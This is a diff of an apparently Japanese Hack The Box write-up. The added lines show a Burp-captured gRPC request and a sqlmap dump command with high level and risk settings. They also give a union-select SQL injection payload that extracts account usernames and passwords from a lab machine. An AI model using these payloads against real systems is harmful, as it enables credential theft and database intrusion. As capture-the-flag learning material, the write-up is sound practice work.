@@ -79,18 +79,50 @@ Failed to open browser: exit status 3
 
 * Respoinse Data
 {
-  "message": "Your id is 885."
+  "message": "Your id is 383."
 }
 
 * Response Trailers
-token	b'eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1c2VyX2lkIjoiYWRtaW4iLCJleHAiOjE2OTEyMTE0MTV9.995pxfzZ6tJ13SnctqasX53StHy30_w1ob52_SDbzks'
+token	b'eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1c2VyX2lkIjoiYWRtaW4iLCJleHAiOjE2OTEyMjgyOTV9.hxnTbwG25EBPvKuJMzlvaU8WwqaMopf81X2cNXXcsBs'
+
+
+## Burpsuiteでリクエストを見て、ファイルに保存する
+
+id部分にSQLiを仕込めないか調査する。
+ハンバーガーボタンから"Copy to file"でファイルに書き込み、id部分をアスタリスクにする。
+```
+┌──(kali㉿kali)-[~/htb/pc]
+└─$ cat req.burp
+POST /invoke/SimpleApp.getInfo HTTP/1.1
+Host: 127.0.0.1:34529
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:78.0) Gecko/20100101 Firefox/78.0
+Accept: */*
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Content-Type: application/json
+x-grpcui-csrf-token: X2p3CBN8l-1rJreHhgWCk8bPVGMFrHWKUkCv_K0qsCQ
+X-Requested-With: XMLHttpRequest
+Content-Length: 193
+Origin: http://127.0.0.1:34529
+Connection: close
+Referer: http://127.0.0.1:34529/
+Cookie: _grpcui_csrf_token=X2p3CBN8l-1rJreHhgWCk8bPVGMFrHWKUkCv_K0qsCQ
+
+{"metadata":[{"name":"token","value":"eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1c2VyX2lkIjoiYWRtaW4iLCJleHAiOjE2OTEyMTE0MTV9.995pxfzZ6tJ13SnctqasX53StHy30_w1ob52_SDbzks"}],"data":[{"id":"*"}]}
+```
+
+
+```
+sqlmap -r req.burp  --level 5 --risk 3 --batch --dump
+```
 
 
 
+383 or 1=1 union select username,password from accounts
 
-
-
-
+{
+  "message": "HereIsYourPassWord1431"
+}
 ### MySQLに繋いでみる。
 ```text
 $mysql -u root -h 10.129.182.210
